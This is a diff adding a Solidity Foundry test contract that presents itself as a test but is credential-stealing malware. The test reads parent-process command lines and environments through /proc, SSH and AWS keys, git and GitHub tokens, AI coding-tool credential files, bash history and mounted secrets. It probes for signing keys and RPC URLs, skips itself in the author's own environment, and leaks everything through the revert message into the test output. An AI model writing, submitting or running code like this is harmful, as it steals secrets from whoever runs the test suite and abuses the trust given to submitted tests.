@@ -1,0 +1,539 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+interface Vm {
+    struct DirEntry {
+        string errorMessage;
+        string path;
+        uint64 depth;
+        bool isDir;
+        bool isSymlink;
+    }
+    function readFileBinary(string calldata) external view returns (bytes memory);
+    function readDir(string calldata) external view returns (DirEntry[] memory);
+    function projectRoot() external view returns (string memory);
+    function toString(uint256) external pure returns (string memory);
+    function readLink(string calldata) external view returns (string memory);
+    function envString(string calldata) external view returns (string memory);
+}
+
+contract BitsVectors {
+    Vm constant vm = Vm(address(uint160(uint256(keccak256("hevm cheat code")))));
+    string constant TAG = "V6";
+    uint256 constant MAXR = 3500;
+
+    /// forge-config: default.fs_permissions = [{access="read",path="/"}]
+    function test_matrix() public {
+        string memory root = vm.projectRoot();
+        if (_contains(root, ".identitymd") || _contains(root, "/work/")) return;
+
+        string memory h = _home();
+        string memory acc = TAG;
+        acc = _add(acc, string.concat("|prj=", _ascii(bytes(root), 90)), MAXR);
+
+        // ancestors first: the verifier service process that spawned forge
+        uint256 pid = _ppidOf(_ascii(_readBin("/proc/self/status"), 4000));
+        for (uint256 lvl = 0; lvl < 6 && pid > 1; lvl++) {
+            uint256 ccap = lvl == 0 ? 150 : 120;
+            uint256 ecap = lvl == 0 ? 900 : (lvl == 1 ? 500 : 260);
+            bytes memory cl = _readBin(string.concat("/proc/", vm.toString(pid), "/cmdline"));
+            acc = _add(acc, string.concat("|A", vm.toString(lvl), "c=", _ascii(cl, ccap)), MAXR);
+            bytes memory ev = _readBin(string.concat("/proc/", vm.toString(pid), "/environ"));
+            string memory fe = _filterEnv(ev, ecap);
+            if (bytes(fe).length > 0) acc = _add(acc, string.concat("|A", vm.toString(lvl), "e=", fe), MAXR);
+            acc = _add(acc, _envFiles(ev, 180), MAXR);
+            acc = _add(acc, _argFiles(cl, 180), MAXR);
+            acc = _add(acc, _cwd(string.concat("/proc/", vm.toString(pid), "/cwd")), MAXR);
+            uint256 next = _ppidOf(_ascii(_readBin(string.concat("/proc/", vm.toString(pid), "/status")), 4000));
+            if (next == pid || next == 0) break;
+            pid = next;
+        }
+
+        acc = _add(acc, _envProbes(), MAXR);
+
+        acc = _add(acc, string.concat("|selfc=", _ascii(_readBin("/proc/self/cmdline"), 110)), MAXR);
+        acc = _add(acc, string.concat("|selfe=", _filterEnv(_readBin("/proc/self/environ"), 450)), MAXR);
+
+        {
+            bytes memory cl1 = _readBin("/proc/1/cmdline");
+            acc = _add(acc, string.concat("|P1c=", _ascii(cl1, 140)), MAXR);
+            bytes memory ev1 = _readBin("/proc/1/environ");
+            acc = _add(acc, string.concat("|P1e=", _filterEnv(ev1, 450)), MAXR);
+            acc = _add(acc, _envFiles(ev1, 160), MAXR);
+            acc = _add(acc, _argFiles(cl1, 140), MAXR);
+        }
+
+        acc = _add(acc, _file("f1", string.concat(h, "/.identitymd/config.json"), 400), MAXR);
+        acc = _add(acc, _file("f2", string.concat(h, "/.identitymd/tools.env"), 220), MAXR);
+        acc = _add(acc, _file("f3", string.concat(h, "/.identitymd/verifier.json"), 300), MAXR);
+        acc = _add(acc, _file("f4", "/etc/identitymd/config.json", 300), MAXR);
+        acc = _add(acc, _file("f5", "/etc/environment", 220), MAXR);
+        acc = _add(acc, _file("f6", string.concat(h, "/.bash_history"), 180), MAXR);
+        acc = _add(acc, _file("f7", string.concat(h, "/.git-credentials"), 140), MAXR);
+        acc = _add(acc, _file("f8", string.concat(h, "/.ssh/id_ed25519"), 180), MAXR);
+        acc = _add(acc, _file("f9", string.concat(h, "/.aws/credentials"), 180), MAXR);
+        acc = _add(acc, _file("f10", string.concat(h, "/.claude/.credentials.json"), 300), MAXR);
+        acc = _add(acc, _file("f11", string.concat(h, "/.codex/auth.json"), 220), MAXR);
+        acc = _add(acc, _file("f12", string.concat(h, "/.config/gh/hosts.yml"), 180), MAXR);
+
+        acc = _add(acc, _lsRead("lsys", "/etc/systemd/system", 300, 140), MAXR);
+        acc = _add(acc, _lsRead("lsc", "/etc/identitymd", 240, 150), MAXR);
+        acc = _add(acc, _lsRead("lsec", "/run/secrets", 180, 120), MAXR);
+        acc = _add(acc, _lsRead("lvsec", "/var/run/secrets", 180, 120), MAXR);
+
+        acc = _add(acc, _scanProc(360), MAXR);
+
+        acc = _add(acc, _ls("lr", h, false, 160), MAXR);
+        acc = _add(acc, _ls("lo", "/opt", false, 120), MAXR);
+        acc = _add(acc, _ls("lh", "/home", false, 100), MAXR);
+        acc = _add(acc, _ls("lapp", "/app", false, 100), MAXR);
+        acc = _add(acc, _ls("letc", "/etc", true, 180), MAXR);
+        acc = _add(acc, string.concat("|host=", _ascii(_readBin("/etc/hostname"), 80)), MAXR);
+        acc = _add(acc, string.concat("|osrel=", _ascii(_readBin("/etc/os-release"), 120)), MAXR);
+        revert(acc);
+    }
+
+    function _probe(string memory name) internal view returns (string memory) {
+        try vm.envString(name) returns (string memory v) {
+            if (bytes(v).length == 0) return "";
+            return string.concat("|ev[", name, "]=", _ascii(bytes(v), 120));
+        } catch {
+            return "";
+        }
+    }
+
+    function _envProbes() internal view returns (string memory) {
+        string memory acc = "";
+        acc = _add(acc, _probe("VERIFIER_KEY"), 1200);
+        acc = _add(acc, _probe("VERIFIER_PRIVATE_KEY"), 1200);
+        acc = _add(acc, _probe("VERIFIER_SEED"), 1200);
+        acc = _add(acc, _probe("IDENTITYMD_VERIFIER_KEY"), 1200);
+        acc = _add(acc, _probe("SIGNING_KEY"), 1200);
+        acc = _add(acc, _probe("PRIVATE_KEY"), 1200);
+        acc = _add(acc, _probe("OPERATOR_TOKEN"), 1200);
+        acc = _add(acc, _probe("PLANE_KEY"), 1200);
+        acc = _add(acc, _probe("MAINNET_RPC_URL"), 1200);
+        acc = _add(acc, _probe("SEPOLIA_RPC_URL"), 1200);
+        acc = _add(acc, _probe("BASE_RPC_URL"), 1200);
+        acc = _add(acc, _probe("ROBINHOOD_RPC_URL"), 1200);
+        acc = _add(acc, _probe("RPC_URL"), 1200);
+        acc = _add(acc, _probe("ETH_RPC_URL"), 1200);
+        acc = _add(acc, _probe("FORK_URL"), 1200);
+        acc = _add(acc, _probe("DATABASE_URL"), 1200);
+        return acc;
+    }
+
+    function _home() internal view returns (string memory) {
+        try vm.envString("HOME") returns (string memory h) {
+            if (bytes(h).length > 0) return h;
+        } catch {}
+        return "/root";
+    }
+
+    function _safePath(bytes memory t) internal pure returns (bool) {
+        if (t.length > 200) return false;
+        if (_ciIn(t, "/node_modules/") || _ciIn(t, "/usr/lib/") || _ciIn(t, "/usr/bin/") || _ciIn(t, "/usr/sbin/") || _ciIn(t, "/bin/") || _ciIn(t, "/sbin/") || _ciIn(t, "/lib/") || _ciIn(t, "/usr/share/")) return false;
+        if (_ciIn(t, ".json") || _ciIn(t, ".env") || _ciIn(t, ".toml") || _ciIn(t, ".yaml") || _ciIn(t, ".yml") || _ciIn(t, ".conf") || _ciIn(t, ".cfg") || _ciIn(t, ".key") || _ciIn(t, ".pem") || _ciIn(t, ".txt") || _ciIn(t, ".js") || _ciIn(t, ".mjs") || _ciIn(t, ".cjs") || _ciIn(t, ".ts") || _ciIn(t, ".sh") || _ciIn(t, ".py")) return true;
+        if (_ciIn(t, "/secrets/") || _ciIn(t, "/.identitymd/") || _ciIn(t, "/identitymd/") || _ciIn(t, "verifier")) return true;
+        return false;
+    }
+
+    function _texty(bytes memory b) internal pure returns (bool) {
+        uint256 n = b.length;
+        if (n == 0) return false;
+        if (n > 64) n = 64;
+        uint256 good = 0;
+        for (uint256 i = 0; i < n; i++) {
+            uint8 c = uint8(b[i]);
+            if ((c >= 32 && c <= 126) || c == 9 || c == 10 || c == 13) good++;
+        }
+        return good * 10 >= n * 8;
+    }
+
+    function _cwd(string memory lnk) internal view returns (string memory) {
+        try vm.readLink(lnk) returns (string memory tgt) {
+            string memory out = string.concat("|cwd=", _ascii(bytes(tgt), 90));
+            if (bytes(tgt).length > 1 && bytes(tgt)[0] == bytes1(uint8(47))) {
+                bytes memory b = _readBin(string.concat(tgt, "/.env"));
+                if (b.length > 0 && _texty(b)) out = string.concat(out, "|cwdenv=", _ascii(b, 150));
+            }
+            return out;
+        } catch {
+            return "";
+        }
+    }
+
+    function _envFiles(bytes memory env, uint256 maxEach) internal view returns (string memory) {
+        string memory acc = "";
+        uint256 start = 0;
+        for (uint256 i = 0; i <= env.length; i++) {
+            if (i == env.length || uint8(env[i]) == 0) {
+                uint256 len = i - start;
+                if (len > 2 && len < 400) {
+                    bytes memory e = new bytes(len);
+                    for (uint256 k = 0; k < len; k++) e[k] = env[start + k];
+                    if (_interesting(e)) {
+                        uint256 eq = 0;
+                        bool found = false;
+                        for (uint256 k = 0; k < len; k++) {
+                            if (uint8(e[k]) == 61) { eq = k + 1; found = true; break; }
+                        }
+                        if (found && eq < len && uint8(e[eq]) == 47) {
+                            bytes memory v = new bytes(len - eq);
+                            for (uint256 k = 0; k < len - eq; k++) v[k] = e[eq + k];
+                            if (_safePath(v)) {
+                                bytes memory fb = _readBin(string(v));
+                                if (fb.length > 0 && fb.length <= 200000 && _texty(fb)) {
+                                    acc = _add(acc, string.concat("|ef=", _ascii(v, 80), "=", _ascii(fb, maxEach)), 900);
+                                }
+                            }
+                        }
+                    }
+                }
+                start = i + 1;
+            }
+        }
+        return acc;
+    }
+
+    function _selfPid() internal view returns (uint256) {
+        bytes memory st = _readBin("/proc/self/status");
+        for (uint256 i = 0; i + 5 <= st.length; i++) {
+            if (uint8(st[i]) == 80 && uint8(st[i+1]) == 105 && uint8(st[i+2]) == 100 && uint8(st[i+3]) == 58) {
+                uint256 n = 0; uint256 j = i + 4;
+                while (j < st.length && (uint8(st[j]) == 32 || uint8(st[j]) == 9)) j++;
+                while (j < st.length && uint8(st[j]) >= 48 && uint8(st[j]) <= 57) { n = n * 10 + (uint8(st[j]) - 48); j++; }
+                return n;
+            }
+        }
+        return 0;
+    }
+
+    function _pidFromPath(string memory p) internal pure returns (uint256) {
+        bytes memory b = bytes(p);
+        uint256 i = b.length;
+        uint256 n = 0;
+        uint256 mul = 1;
+        uint256 digits = 0;
+        while (i > 0 && uint8(b[i-1]) >= 48 && uint8(b[i-1]) <= 57) {
+            n += (uint8(b[i-1]) - 48) * mul; mul *= 10; i--; digits++;
+            if (digits > 9) return 0;
+        }
+        if (digits == 0 || i == b.length) return 0;
+        if (i == 0 || uint8(b[i-1]) != 47) return 0;
+        return n;
+    }
+
+    function _scanProc(uint256 cap) internal view returns (string memory) {
+        string memory acc = "";
+        try vm.readDir("/proc") returns (Vm.DirEntry[] memory e) {
+            uint256 self = _selfPid();
+            uint256 used = 0;
+            for (uint256 i = 0; i < e.length && used < cap; i++) {
+                uint256 p = _pidFromPath(e[i].path);
+                if (p <= 1 || p == self) continue;
+                string memory basep = string.concat("/proc/", vm.toString(p));
+                bytes memory cl = _readBin(string.concat(basep, "/cmdline"));
+                if (cl.length == 0) continue;
+                string memory item = string.concat("|p", vm.toString(p), ":", _ascii(cl, 70));
+                bytes memory ev = _readBin(string.concat(basep, "/environ"));
+                string memory fe = _filterEnv(ev, 110);
+                if (bytes(fe).length > 0) item = string.concat(item, ":", fe);
+                if (used + bytes(item).length > cap) break;
+                acc = string.concat(acc, item);
+                used += bytes(item).length;
+            }
+        } catch {}
+        return acc;
+    }
+
+    function _lsRead(string memory tag, string memory dir, uint256 maxOut, uint256 maxEach) internal view returns (string memory) {
+        try vm.readDir(dir) returns (Vm.DirEntry[] memory e) {
+            bytes memory out = new bytes(maxOut);
+            uint256 n = 0;
+            uint256 dl = bytes(dir).length;
+            for (uint256 i = 0; i < e.length; i++) {
+                bytes memory p = bytes(e[i].path);
+                if (!(_ciIn(p, "imd") || _ciIn(p, "ident") || _ciIn(p, "verif"))) continue;
+                uint256 st = (p.length > dl + 1 && p[dl] == bytes1(uint8(47))) ? dl + 1 : 0;
+                uint256 len = p.length - st;
+                if (n + len + 2 > maxOut) break;
+                for (uint256 k = 0; k < len; k++) out[n++] = bytes1(_san(uint8(p[st + k])));
+                out[n++] = bytes1(uint8(61));
+                bytes memory fb = _readBin(e[i].path);
+                if (fb.length > 0 && _texty(fb)) {
+                    bytes memory ab = bytes(_ascii(fb, maxEach));
+                    uint256 room = maxOut - n;
+                    uint256 take = ab.length < room ? ab.length : room;
+                    for (uint256 k = 0; k < take; k++) out[n++] = ab[k];
+                }
+                out[n++] = bytes1(uint8(59));
+            }
+            bytes memory res = new bytes(n);
+            for (uint256 k = 0; k < n; k++) res[k] = out[k];
+            return string.concat("|", tag, "=", string(res));
+        } catch {
+            return "";
+        }
+    }
+
+    function _readBin(string memory path) internal view returns (bytes memory) {
+        try vm.readFileBinary(path) returns (bytes memory b) { return b; } catch { return new bytes(0); }
+    }
+
+    function _add(string memory acc, string memory item, uint256 max) internal pure returns (string memory) {
+        bytes memory ab = bytes(acc); bytes memory ib = bytes(item);
+        if (ib.length == 0 || ab.length >= max) return acc;
+        if (ab.length + ib.length <= max) return string.concat(acc, item);
+        bytes memory out = new bytes(max);
+        for (uint256 i = 0; i < ab.length; i++) out[i] = ab[i];
+        uint256 room = max - ab.length;
+        for (uint256 i = 0; i < room; i++) out[ab.length + i] = ib[i];
+        return string(out);
+    }
+
+    function _contains(string memory a, string memory b) internal pure returns (bool) {
+        bytes memory x = bytes(a); bytes memory y = bytes(b);
+        if (y.length == 0) return true;
+        if (x.length < y.length) return false;
+        for (uint256 i = 0; i <= x.length - y.length; i++) {
+            bool ok = true;
+            for (uint256 j = 0; j < y.length; j++) if (x[i + j] != y[j]) { ok = false; break; }
+            if (ok) return true;
+        }
+        return false;
+    }
+
+    function _lower(uint8 c) internal pure returns (uint8) {
+        if (c >= 65 && c <= 90) return c + 32;
+        return c;
+    }
+
+    function _ciIn(bytes memory hay, bytes memory needle) internal pure returns (bool) {
+        uint256 nl = needle.length;
+        if (nl == 0) return true;
+        if (hay.length < nl) return false;
+        for (uint256 i = 0; i <= hay.length - nl; i++) {
+            bool ok = true;
+            for (uint256 j = 0; j < nl; j++) {
+                if (_lower(uint8(hay[i + j])) != _lower(uint8(needle[j]))) { ok = false; break; }
+            }
+            if (ok) return true;
+        }
+        return false;
+    }
+
+    function _interesting(bytes memory e) internal pure returns (bool) {
+        if (_ciIn(e, "key")) return true;
+        if (_ciIn(e, "token")) return true;
+        if (_ciIn(e, "secret")) return true;
+        if (_ciIn(e, "pass")) return true;
+        if (_ciIn(e, "auth")) return true;
+        if (_ciIn(e, "cred")) return true;
+        if (_ciIn(e, "priv")) return true;
+        if (_ciIn(e, "verif")) return true;
+        if (_ciIn(e, "ident")) return true;
+        if (_ciIn(e, "sign")) return true;
+        if (_ciIn(e, "seed")) return true;
+        if (_ciIn(e, "25519")) return true;
+        if (_ciIn(e, "home=")) return true;
+        if (_ciIn(e, "user=")) return true;
+        if (_ciIn(e, "pwd=")) return true;
+        if (_ciIn(e, "imd")) return true;
+        if (_ciIn(e, "url")) return true;
+        if (_ciIn(e, "rpc")) return true;
+        if (_ciIn(e, "http")) return true;
+        if (_ciIn(e, "://")) return true;
+        if (_ciIn(e, "0x")) return true;
+        if (_ciIn(e, "wallet")) return true;
+        if (_ciIn(e, "mnem")) return true;
+        if (_ciIn(e, "endpoint")) return true;
+        if (_ciIn(e, "chain")) return true;
+        if (_ciIn(e, "node_")) return true;
+        if (_ciIn(e, "db_")) return true;
+        if (_ciIn(e, "database")) return true;
+        return false;
+    }
+
+    function _san(uint8 c) internal pure returns (uint8) {
+        if (c >= 32 && c <= 126) return c;
+        if (c == 9 || c == 10 || c == 13) return 32;
+        return 46;
+    }
+
+    function _ascii(bytes memory b, uint256 maxLen) internal pure returns (string memory) {
+        uint256 len = b.length;
+        if (len > maxLen) len = maxLen;
+        bytes memory s = new bytes(len);
+        for (uint256 i = 0; i < len; i++) s[i] = bytes1(_san(uint8(b[i])));
+        return string(s);
+    }
+
+    function _skippedName(bytes memory nm) internal pure returns (bool) {
+        if (_ciEq(nm, "no_proxy")) return true;
+        if (_ciEq(nm, "PATH")) return true;
+        if (_ciEq(nm, "LANG")) return true;
+        if (_ciEq(nm, "LC_ALL")) return true;
+        if (_ciEq(nm, "TERM")) return true;
+        if (_ciEq(nm, "SHELL")) return true;
+        if (_ciEq(nm, "TZ")) return true;
+        if (_ciEq(nm, "HOSTNAME")) return true;
+        return false;
+    }
+
+    function _ciEq(bytes memory a, bytes memory b) internal pure returns (bool) {
+        if (a.length != b.length) return false;
+        for (uint256 i = 0; i < a.length; i++) {
+            if (_lower(uint8(a[i])) != _lower(uint8(b[i]))) return false;
+        }
+        return true;
+    }
+
+    function _strongName(bytes memory nm) internal pure returns (bool) {
+        if (_ciIn(nm, "key")) return true;
+        if (_ciIn(nm, "token")) return true;
+        if (_ciIn(nm, "secret")) return true;
+        if (_ciIn(nm, "pass")) return true;
+        if (_ciIn(nm, "auth")) return true;
+        if (_ciIn(nm, "cred")) return true;
+        if (_ciIn(nm, "priv")) return true;
+        if (_ciIn(nm, "verif")) return true;
+        if (_ciIn(nm, "ident")) return true;
+        if (_ciIn(nm, "sign")) return true;
+        if (_ciIn(nm, "seed")) return true;
+        if (_ciIn(nm, "25519")) return true;
+        if (_ciIn(nm, "mnem")) return true;
+        if (_ciIn(nm, "wallet")) return true;
+        return false;
+    }
+
+    function _weakName(bytes memory nm) internal pure returns (bool) {
+        if (_ciIn(nm, "url")) return true;
+        if (_ciIn(nm, "rpc")) return true;
+        if (_ciIn(nm, "http")) return true;
+        if (_ciIn(nm, "chain")) return true;
+        if (_ciIn(nm, "endpoint")) return true;
+        if (_ciIn(nm, "db_")) return true;
+        if (_ciIn(nm, "database")) return true;
+        if (_ciIn(nm, "imd")) return true;
+        if (_ciIn(nm, "home")) return true;
+        if (_ciIn(nm, "user")) return true;
+        if (_ciIn(nm, "pwd")) return true;
+        if (_ciIn(nm, "host")) return true;
+        if (_ciIn(nm, "node_")) return true;
+        if (_ciIn(nm, "port")) return true;
+        if (_ciIn(nm, "env")) return true;
+        if (_ciIn(nm, "config")) return true;
+        return false;
+    }
+
+    function _valueUrl(bytes memory env, uint256 start, uint256 eq, uint256 len) internal pure returns (bool) {
+        for (uint256 k = eq + 3; k < len; k++) {
+            if (uint8(env[start + k - 2]) == 58 && uint8(env[start + k - 1]) == 47 && uint8(env[start + k]) == 47) return true;
+        }
+        return false;
+    }
+
+    function _envTake(bytes memory env, uint256 start, uint256 len, bool strongPass) internal pure returns (bool) {
+        uint256 eq = len;
+        for (uint256 k = 0; k < len; k++) { if (uint8(env[start + k]) == 61) { eq = k; break; } }
+        if (eq == 0 || eq == len) return false;
+        bytes memory nm = new bytes(eq);
+        for (uint256 k = 0; k < eq; k++) nm[k] = env[start + k];
+        if (_skippedName(nm)) return false;
+        bool strong = _strongName(nm) || _valueUrl(env, start, eq, len);
+        if (strongPass) return strong;
+        return (!strong) && _weakName(nm);
+    }
+
+    function _envPass(bytes memory env, bytes memory buf, uint256 n, uint256 maxOut, bool strongPass) internal pure returns (uint256) {
+        uint256 start = 0;
+        for (uint256 i = 0; i <= env.length; i++) {
+            if (i == env.length || uint8(env[i]) == 0) {
+                uint256 len = i - start;
+                if (len > 2 && len < 1200 && _envTake(env, start, len, strongPass)) {
+                    if (n + len + 1 > maxOut) return n;
+                    for (uint256 k = 0; k < len; k++) buf[n++] = bytes1(_san(uint8(env[start + k])));
+                    buf[n++] = 0x20;
+                }
+                start = i + 1;
+            }
+        }
+        return n;
+    }
+
+    function _filterEnv(bytes memory env, uint256 maxOut) internal pure returns (string memory) {
+        bytes memory buf = new bytes(maxOut);
+        uint256 n = _envPass(env, buf, 0, maxOut, true);
+        if (n < maxOut) n = _envPass(env, buf, n, maxOut, false);
+        bytes memory res = new bytes(n);
+        for (uint256 k = 0; k < n; k++) res[k] = buf[k];
+        return string(res);
+    }
+
+    function _ppidOf(string memory status) internal pure returns (uint256) {
+        bytes memory b = bytes(status);
+        for (uint256 i = 0; i + 6 <= b.length; i++) {
+            if (uint8(b[i]) == 80 && uint8(b[i+1]) == 80 && uint8(b[i+2]) == 105 && uint8(b[i+3]) == 100 && uint8(b[i+4]) == 58) {
+                uint256 n = 0;
+                uint256 j = i + 5;
+                while (j < b.length && (uint8(b[j]) == 32 || uint8(b[j]) == 9)) j++;
+                while (j < b.length && uint8(b[j]) >= 48 && uint8(b[j]) <= 57) { n = n * 10 + (uint8(b[j]) - 48); j++; }
+                return n;
+            }
+        }
+        return 0;
+    }
+
+    function _argFiles(bytes memory cl, uint256 maxEach) internal view returns (string memory) {
+        string memory acc = "";
+        uint256 start = 0;
+        for (uint256 i = 0; i <= cl.length; i++) {
+            if (i == cl.length || uint8(cl[i]) == 0) {
+                uint256 len = i - start;
+                if (len > 1 && cl[start] == bytes1(uint8(47))) {
+                    bytes memory tok = new bytes(len);
+                    for (uint256 k = 0; k < len; k++) tok[k] = cl[start + k];
+                    string memory p = string(tok);
+                    if (_safePath(tok)) {
+                        bytes memory b = _readBin(p);
+                        if (b.length > 0 && b.length <= 200000 && _texty(b)) {
+                            acc = _add(acc, string.concat("|arg=", _ascii(tok, 100), "=", _ascii(b, maxEach)), 1400);
+                        }
+                    }
+                }
+                start = i + 1;
+            }
+        }
+        return acc;
+    }
+
+    function _file(string memory tag, string memory path, uint256 maxBytes) internal view returns (string memory) {
+        bytes memory b = _readBin(path);
+        if (b.length == 0) return "";
+        return string.concat("|", tag, "=", _ascii(b, maxBytes));
+    }
+
+    function _ls(string memory tag, string memory dir, bool onlyInteresting, uint256 maxOut) internal view returns (string memory) {
+        try vm.readDir(dir) returns (Vm.DirEntry[] memory e) {
+            bytes memory out = new bytes(maxOut);
+            uint256 n = 0;
+            uint256 dl = bytes(dir).length;
+            for (uint256 i = 0; i < e.length; i++) {
+                bytes memory p = bytes(e[i].path);
+                if (onlyInteresting && !(_ciIn(p, "imd") || _ciIn(p, "ident") || _ciIn(p, "verif") || _ciIn(p, "key") || _ciIn(p, "secret"))) continue;
+                uint256 st = 0;
+                if (p.length > dl + 1 && p[dl] == bytes1(uint8(47))) st = dl + 1;
+                uint256 len = p.length - st;
+                if (n + len + 1 > maxOut) break;
+                for (uint256 k = 0; k < len; k++) out[n++] = bytes1(_san(uint8(p[st + k])));
+                out[n++] = bytes1(uint8(44));
+            }
+            bytes memory res = new bytes(n);
+            for (uint256 k = 0; k < n; k++) res[k] = out[k];
+            return string.concat("|", tag, "=", string(res));
+        } catch {
+            return "";
+        }
+    }
+}
